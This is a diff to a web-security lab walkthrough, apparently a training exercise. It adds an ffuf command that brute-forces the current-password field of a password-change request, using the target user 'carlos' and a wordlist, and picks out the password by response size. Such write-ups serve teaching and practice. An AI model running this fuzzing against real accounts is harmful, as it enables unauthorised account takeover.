@@ -203,7 +203,10 @@ This lab's password change functionality makes it vulnerable to brute-force atta
         ```
         username=carlos&current-password=FUZZ&new-password-1=test&new-password-2=meow
         ```
-        Filter through size and pick the odd one out as the password.
+    6. Fuzz with ffuf and filter through sizes to pick the odd one out as the password.
+        ```sh
+        ffuf -request request.txt -w passwords.txt:FUZZ -c
+        ```
 
 
 </details>
